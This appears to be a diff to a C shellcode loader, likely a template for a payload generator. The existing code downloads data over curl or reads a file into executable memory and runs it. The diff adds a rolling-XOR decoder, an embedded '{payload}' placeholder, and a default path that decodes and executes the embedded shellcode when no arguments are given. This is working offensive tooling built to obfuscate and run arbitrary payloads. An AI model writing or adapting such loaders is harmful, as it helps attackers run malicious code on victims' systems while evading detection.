@@ -13,6 +13,21 @@ void decode(void *buf, size_t size) {
     #endif
 }
 
+void decode_rolling_xor(void * buf, size_t size, unsigned char initial_key) {
+    #ifdef ENCODING_ROLLING_XOR
+    unsigned char current_key = initial_key;
+    
+    for (unsigned int i = 0; i < size; i++) {
+        unsigned char encrypted_byte = ((unsigned char *)buf)[i];
+        unsigned char positional_key = (current_key + i) % 256;
+
+        ((unsigned char *)buf)[i] = encrypted_byte ^ positional_key;
+        
+        current_key = encrypted_byte;
+    }
+    #endif
+}
+
 void run_curl(char *url) {
 
     struct MemoryStruct chunk;
@@ -38,7 +53,12 @@ void run_file(char * filename) {
     fseek(file, 0, SEEK_SET);
     void *exec_mem = mmap(NULL, size, PROT_READ|PROT_WRITE|PROT_EXEC,
                           MAP_ANON|MAP_PRIVATE, -1, 0);
-    fread(exec_mem, 1, size, file);
+    if (fread(exec_mem, 1, size, file) != size) {
+        perror("fread");
+        fclose(file);
+        munmap(exec_mem, size);
+        return;
+    }
     decode(exec_mem, size);
     fclose(file); 
     int (*func)() = (int(*)())exec_mem;
@@ -46,13 +66,20 @@ void run_file(char * filename) {
     munmap(exec_mem, size);
 }
 
+void run_encoded_buffer() {    
+    {payload}
+    decode_rolling_xor(payload, payload_len, initial_key);
+    int (*func)() = (int(*)())payload;
+    func();
+
+}
+
 int main (int argc, char *argv[])
 {
     if (argc < 2) {
-        printf("Usage: %s <url>\n", argv[0]);
-        return 0;
+        run_encoded_buffer();
     }
-    if (strstr(argv[1], "http")) {
+    else if (strstr(argv[1], "http")) {
         int index = strstr(argv[1], "http") - argv[1];
         if (index ==0) {
             run_curl(argv[1]);  
